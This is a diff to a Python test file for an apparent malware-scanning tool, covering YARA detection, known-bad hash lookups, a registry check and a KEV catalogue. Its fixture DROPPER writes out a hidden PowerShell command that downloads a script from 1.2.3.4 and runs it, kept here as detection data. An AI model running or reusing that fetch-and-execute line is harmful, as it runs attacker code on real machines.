@@ -5,7 +5,8 @@ import filescan
 import intel
 import yara_engine
 
-EICAR = b"X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*"
+from samples import eicar
+EICAR = eicar()
 DROPPER = 'powershell -nop -w hidden -enc SQBFAFgA\nIEX (New-Object Net.WebClient).DownloadString("http://1.2.3.4/a.ps1")\n'
 
 
@@ -28,7 +29,7 @@ def test_yara_alone_catches_the_test_file_and_a_dropper_without_internet(tmp_pat
     monkeypatch.setattr(intel, "keys", lambda: {"vt": "", "nvd": ""})
     res = _run(tmp_path, "e.com", EICAR, "pe")
     assert "yara-Test_File_EICAR" in _ids(res) and res["vt"] is None
-    assert "VirusTotal key not set" in res["note"]            # it says why VirusTotal did not run, it does not stay silent
+    assert "No VirusTotal key" in res["note"]            # it says why VirusTotal did not run, it does not stay silent
     assert "yara-Script_Downloader" in _ids(_run(tmp_path, "a.ps1", DROPPER, "script"))
 
 
@@ -74,3 +75,35 @@ def test_a_picture_that_is_really_a_script_is_still_read_under_its_real_name(tmp
     res2 = _run(tmp_path, "run.ps1", DROPPER, "script", allow_vt=False)
     assert "dl-exec-ps" in _ids(res2)
     assert _ids(res2) >= {"dl-exec-ps"} and res["yara"]["file_matches"], "YARA reads the bytes whatever the name is"
+
+
+def test_known_bad_hash_is_caught_without_a_virustotal_key(tmp_path, monkeypatch):
+    import hashlib
+    import hashdb
+    data = b"definitely-not-a-real-sample-" + os.urandom(8)
+    lst = tmp_path / "bad.txt"
+    lst.write_text(f"{hashlib.sha256(data).hexdigest()} TestFamily\n{hashlib.md5(data).hexdigest()} TestFamily\n")
+    monkeypatch.setattr(hashdb, "_files", lambda: [lst])
+    monkeypatch.setattr(hashdb, "cymru", lambda h, timeout=4.0: {"checked": True, "malware": False, "error": ""})
+    monkeypatch.setattr(intel, "keys", lambda: {"vt": "", "nvd": ""})
+    res = _run(tmp_path, "sample.bin", data, "binary")
+    assert "known-bad-hash" in _ids(res), res["findings"]
+    out = intel.hash_check(intel.HashIn(sha256=hashlib.sha256(data).hexdigest()))
+    assert out["status"] == "malware" and out["local_match"] == "TestFamily"
+    unknown = intel.hash_check(intel.HashIn(sha256="b" * 64))
+    assert unknown["status"] == "unknown" and any("NOT proof" in n for n in unknown["notes"])
+
+
+def test_online_registry_hit_marks_a_file_malware_without_a_key(tmp_path, monkeypatch):
+    import hashdb
+    monkeypatch.setattr(hashdb, "_files", lambda: [])
+    monkeypatch.setattr(hashdb, "cymru", lambda h, timeout=4.0: {"checked": True, "malware": True, "error": ""})
+    monkeypatch.setattr(intel, "keys", lambda: {"vt": "", "nvd": ""})
+    assert "registry-malware" in _ids(_run(tmp_path, "z.bin", b"abc123", "binary"))
+
+
+def test_offline_kev_lookup():
+    import kev
+    assert kev.stats()["count"] > 1000
+    assert kev.lookup("Google Chrome", "Google")
+    assert kev.lookup("zzz not a product") == []
